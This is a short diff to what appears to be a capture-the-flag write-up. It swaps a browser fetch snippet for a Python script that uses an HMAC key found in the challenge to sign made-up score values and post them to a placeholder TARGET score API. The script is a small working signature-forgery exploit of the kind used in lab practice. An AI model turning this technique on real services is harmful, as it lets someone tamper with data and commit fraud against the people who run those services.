@@ -44,13 +44,12 @@ You can do this two ways:
 
 
 ```js
-const s = 1337; // try a round number
-const sig = hmacSha256Hex("yeti-loves-round-numbers", String(s));
-fetch("/api/score", {
-  method:"POST",
-  headers:{"Content-Type":"application/json"},
-  body: JSON.stringify({score:s, sig})
-}).then(r=>r.json()).then(console.log);
+import hmac, hashlib, json, requests
+key=b"yeti-loves-round-numbers"
+for s in [10,100,1000,1337,9999,100000,1000000]:
+    sig=hmac.new(key,str(s).encode(),hashlib.sha256).hexdigest()
+    r=requests.post("http://TARGET/api/score",json={"score":s,"sig":sig})
+    print(s, r.text)
 ```
 
 
